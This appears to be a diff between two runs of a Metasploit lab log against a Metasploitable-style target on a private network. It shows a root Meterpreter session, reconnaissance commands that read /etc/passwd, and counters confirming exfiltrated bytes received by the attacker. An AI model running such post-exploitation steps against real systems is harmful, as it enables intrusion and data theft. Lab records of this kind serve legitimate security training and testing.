@@ -1,4 +1,4 @@
-[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:44783) at 2026-12-26 15:25:45 -0500
+[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:44641) at 2026-12-26 16:35:09 -0500
 resource (/tmp/p4/chain.rc)> sessions -i 1 -c "id; hostname; uname -a; pwd; ls /home; head -3 /etc/passwd; ls -ld /var/www/html"
 [*] Running 'id; hostname; uname -a; pwd; ls /home; head -3 /etc/passwd; ls -ld /var/www/html' on meterpreter session 1 (192.168.56.20)
 uid=0(root) gid=0(root) groups=0(root)
@@ -6,11 +6,12 @@ Linux ubuntu 3.13.0-24-generic #46-Ubuntu SMP Thu Apr 10 19:11:08 UTC 2014 x86_6
 root:x:0:0:root:/root:/bin/bash
 resource (/tmp/p4/chain.rc)> sessions -i 1 -c "ls -l /tmp/ms3lab-exfil.bin; head -c 40 /tmp/ms3lab-exfil.bin | strings | head -2"
 [*] Running 'ls -l /tmp/ms3lab-exfil.bin; head -c 40 /tmp/ms3lab-exfil.bin | strings | head -2' on meterpreter session 1 (192.168.56.20)
--rw-r--r-- 1 root root 180013 Dec 26 20:26 /tmp/ms3lab-exfil.bin
+-rw-r--r-- 1 root root 180013 Dec 26 21:36 /tmp/ms3lab-exfil.bin
 foothold sessions: 1
 beacon connections observed on the attacker: 0
 0
 beacon bytes on the attacker: 172
 exfil bytes received on the attacker: 180013
 MS3LAB-EXFIL
+7QNj
 === END PART 4 ===
